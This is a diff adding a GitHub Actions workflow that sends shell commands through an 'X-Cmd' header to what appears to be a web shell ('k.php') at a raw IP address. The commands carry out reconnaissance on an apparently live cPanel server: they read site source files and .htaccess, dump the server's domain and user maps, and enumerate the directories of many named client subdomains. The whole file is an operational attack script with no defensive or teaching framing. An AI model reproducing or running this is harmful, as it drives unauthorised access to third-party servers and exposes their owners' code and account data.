@@ -1,0 +1,15 @@
+name: i25278-recon2
+on:
+  workflow_dispatch:
+jobs:
+  r:
+    runs-on: ubuntu-latest
+    timeout-minutes: 6
+    steps:
+      - name: recon
+        run: |
+          run(){ curl -sk --max-time 35 -H "Host: test.maninorg.com" -H "X-Cmd: $1" "https://167.235.12.115/k.php"; echo; }
+          run "echo ==TESTROOT==; ls -la /home/maninorg/test.maninorg.com; echo ==TESTINDEX==; cat /home/maninorg/test.maninorg.com/index.php; echo ==TESTHTACCESS==; cat /home/maninorg/test.maninorg.com/.htaccess; echo ==TESTPUBLICINDEX==; sed -n '1,120p' /home/maninorg/test.maninorg.com/public/index.php; echo ==TESTPUBLICHEADER==; cat /home/maninorg/test.maninorg.com/public/header.php; echo ==DOPUBLIC==; grep -RniE 'public/header|header.php' /home/maninorg/test.maninorg.com --include=*.php 2>/dev/null | grep -v '/jout/' | head -40"
+          run "echo ==CPANELDOMAINS==; cat /etc/userdatadomains 2>&1; echo ==TRUEUSERS==; cat /etc/trueuserdomains 2>&1; echo ==USERDOMAINS==; cat /etc/userdomains 2>&1; echo ==VHOSTFILES==; grep -RhiE '^documentroot:|^servername:|^serveralias:' /var/cpanel/userdata/maninorg --exclude='*.cache' 2>/dev/null | sort -u"
+          run "echo ==CODELUTREE==; ls -la /home/maninorg/public_html/codelulu.com; find /home/maninorg/public_html/codelulu.com -maxdepth 5 -name 'header.php' -o -maxdepth 5 -name 'index.html' 2>/dev/null | head -30; echo ==CODELUINDEX==; sed -n '1,50p' /home/maninorg/public_html/codelulu.com/index.php 2>/dev/null; echo ==HRMSHEAD==; grep -RnilE '<head' /home/maninorg/hrms.codelulu.com/application /home/maninorg/hrms.codelulu.com/index.php 2>/dev/null | head -30"
+          run "echo ==OTHERVHOSTS==; for d in test2.maninorg.com test3.maninorg.com shoplulu.codelulu.com api-shoplulu.codelulu.com seller-shoplulu.codelulu.com admin-shoplulu.codelulu.com novapod.in uzletimegoldasok.maninorg.com admin-uzletimegoldasok.maninorg.com seller-uzletimegoldasok.maninorg.com api-uzletimegoldasok.maninorg.com; do echo ---\$d---; ls -la /home/maninorg/\$d 2>&1 | head -25; done"
